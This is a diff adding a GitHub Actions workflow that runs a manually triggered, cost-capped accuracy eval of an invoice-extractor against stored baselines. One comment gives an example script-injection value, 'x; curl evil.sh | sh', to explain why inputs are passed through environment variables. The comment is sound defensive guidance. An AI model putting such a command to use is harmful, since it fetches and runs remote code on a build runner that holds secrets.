@@ -1,0 +1,47 @@
+# Accuracy regression check (ADR 0014). Paid: every run calls the LLM, so it
+# never runs on push. Start it by hand (Actions tab > Eval > Run workflow)
+# after a change to the prompt, the schema or the model.
+name: Eval
+
+on:
+  workflow_dispatch:
+    inputs:
+      model:
+        description: Model to evaluate (its baseline must exist in eval/baselines/)
+        default: claude-sonnet-5-5
+        type: choice
+        options: [claude-opus-5-5, claude-sonnet-5-5, claude-haiku-5-5]
+      max_cost:
+        description: Stop starting new documents above this many USD
+        default: "2"
+
+permissions:
+  contents: read
+
+jobs:
+  eval:
+    name: Compare with the baseline
+    runs-on: ubuntu-24.04
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+      - uses: astral-sh/setup-uv@36300bab3f61b84e19f32b6bd26b7897f3c7e951 # v10.4.2
+      - name: Install dependencies
+        run: uv sync --locked
+      - name: Run the benchmark
+        env:
+          # Repository secret (Settings > Secrets and variables > Actions).
+          ANTHROPIC_API_KEY: ${{ secrets.ANTHROPIC_API_KEY }}
+          MODEL: ${{ inputs.model }}
+          MAX_COST: ${{ inputs.max_cost }}
+        # Inputs go through env vars, never pasted into the script: a value
+        # like "x; curl evil.sh | sh" stays a plain string (script injection).
+        run: >-
+          uv run invoice-extractor eval run --model "$MODEL"
+          --max-cost "$MAX_COST" --output run.json
+      - name: Fail if worse than the baseline
+        env:
+          MODEL: ${{ inputs.model }}
+        run: uv run invoice-extractor eval compare "eval/baselines/$MODEL.json" run.json
